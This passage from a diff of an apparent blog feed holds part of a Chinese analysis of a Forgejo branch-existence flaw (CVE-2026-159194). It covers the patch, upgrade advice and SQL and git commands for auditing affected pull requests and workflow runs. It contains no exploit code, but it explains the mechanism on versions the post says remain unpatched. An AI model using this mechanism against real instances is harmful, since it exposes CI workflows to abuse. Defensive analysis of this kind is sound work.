-<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"> func (repo *Repository) IsBranchExist(name string) bool &#123;</span><br><span class="line"> 	if repo == nil || name == &quot;&quot; &#123;</span><br><span class="line"> 		return false</span><br><span class="line"> 	&#125;</span><br><span class="line"><span class="deletion">-	return repo.IsReferenceExist(BranchPrefix + name)</span></span><br><span class="line"><span class="addition">+	return IsBranchExist(repo.Ctx, repo.Path, name)</span></span><br><span class="line"> &#125;</span><br></pre></td></tr></table></figure>
-<p>新的包级  <code>IsBranchExist</code> （ <code>repo_branch.go:24-26</code> ）只有一句：</p>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">func</span> <span class="title">IsBranchExist</span><span class="params">(ctx context.Context, repoPath, name <span class="keyword">string</span>)</span> <span class="title">bool</span></span> &#123;</span><br><span class="line">	<span class="keyword">return</span> NewCommand(ctx, <span class="string">&quot;show-ref&quot;</span>, <span class="string">&quot;--verify&quot;</span>, <span class="string">&quot;--quiet&quot;</span>).AddDashesAndList(BranchPrefix+name).Run(&amp;RunOpts&#123;Dir: repoPath&#125;) == <span class="literal">nil</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p><code>show-ref --verify</code>  只做精确的 ref 查找，不解析 revision 语法，也不会展开通配符。其余改动是在各调用点补上校验： <code>services/pull/pull.go</code>  建 PR 时检查一次、 <code>services/actions/notifier_helper.go</code>  检测 workflow 前再检查一次，API 和 Web 层各自做好错误码映射。</p>
-<h2 id="排查与升级建议"><a class="anchor" href="#排查与升级建议">#</a> 排查与升级建议</h2>
-<p>升级到 15.0.15 或 17.0.5（16.x 没有修复版本）。已经升完的实例，可以用下面这条 SQL 翻历史 PR：</p>
-<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="keyword">id</span>, <span class="string">&quot;index&quot;</span>, base_branch, head_branch, merge_base</span><br><span class="line"><span class="keyword">FROM</span> pull_request</span><br><span class="line"><span class="keyword">WHERE</span> base_branch GLOB <span class="string">&#x27;*-*-g*&#x27;</span>;</span><br></pre></td></tr></table></figure>
-<p>命中的行再跑一次  <code>git show-ref --verify refs/heads/&lt;base_branch&gt;</code> ，退出码非 0 就是「这个名字从来不是分支」：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">git show-ref --verify --quiet <span class="string">&quot;refs/heads/<span class="variable">$BASE</span>&quot;</span>; <span class="built_in">echo</span> $?   <span class="comment"># 1 = 不是分支</span></span><br></pre></td></tr></table></figure>
-<p>再查一遍 action_run：如果  <code>workflow_source_commit</code>  指向的 commit 不在任何分支上（ <code>git branch --contains</code>  为空），且该 run 的  <code>trigger_event</code>  是  <code>pull_request_target</code> ，基本就能确认踩中了这个问题。另外如果看到  <code>workflow_dispatch</code>  run 的  <code>ref</code>  长成  <code>refs/tags/&lt;describe 串&gt;</code> ，也值得顺手核实一下，正常操作不会生成这种 ref。</p>
-<h2 id="小结"><a class="anchor" href="#小结">#</a> 小结</h2>
-<p>这个补丁处理得很彻底：把  <code>IsBranchExist</code>  从「git 能解析就算存在」换成  <code>show-ref</code>  精确查找，整族 revision 表达式一次全关掉；调用点和 notifier 的双重校验也把历史遗留 PR、修改 base 和删分支留下的影子分支都兜住了。公开分析如果只盯着 describe 写法，很容易让人误以为修的是某种语法；其实问题根源在于拿 git revision 解析器去当 ref 查找用了。另外  <code>refs/pull/1/head</code>  在旧代码里本来也过不了  <code>IsBranchExist</code> ，验证时别拿它当旧逻辑的通过样本。</p>
-]]></content>
-      <categories>
-        <category>安全研究</category>
-      </categories>
-      <tags>
-        <tag>漏洞分析</tag>
-        <tag>CVE-2026-159194</tag>
-        <tag>Forgejo</tag>
-        <tag>pull_request_target</tag>
-        <tag>Git</tag>
       </tags>
   </entry>
   <entry>
